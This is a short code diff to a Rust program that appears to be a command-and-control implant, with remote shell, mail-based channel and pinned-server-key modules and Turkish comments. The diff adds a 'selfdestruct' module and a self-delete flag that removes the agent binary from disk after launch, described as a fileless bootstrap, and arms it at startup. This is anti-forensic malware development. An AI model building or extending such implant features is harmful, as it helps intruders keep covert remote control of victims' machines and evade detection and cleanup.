@@ -23,6 +23,7 @@ pub mod logging;
 pub mod machine;
 pub mod mail_client;
 pub mod outbox;
+pub mod selfdestruct;
 pub mod session;
 pub mod shell_batch;
 pub mod shell_pty;
@@ -80,6 +81,9 @@ pub struct AgentArgs {
     /// Sunucunun posta adresi (agent buraya gönderir)
     #[arg(long)]
     mail_server_address: Option<String>,
+    /// Bu dosyayı başlattıktan sonra diskten sil (fileless bootstrap).
+    #[arg(long)]
+    self_delete: bool,
     /// Kendi terminalinde ayrintili log goster (diske asla yazmaz).
     #[arg(long)]
     debug: bool,
@@ -958,6 +962,9 @@ fn pinned_server_key(args: &AgentArgs) -> Result<[u8; c2_noise::KEY_LEN], String
 
 pub async fn run(args: AgentArgs) {
     crate::logging::init(args.debug || std::env::var("C2_DEBUG").ok().as_deref() == Some("1"));
+    if args.self_delete {
+        selfdestruct::arm();
+    }
     let token = args
         .token
         .clone()
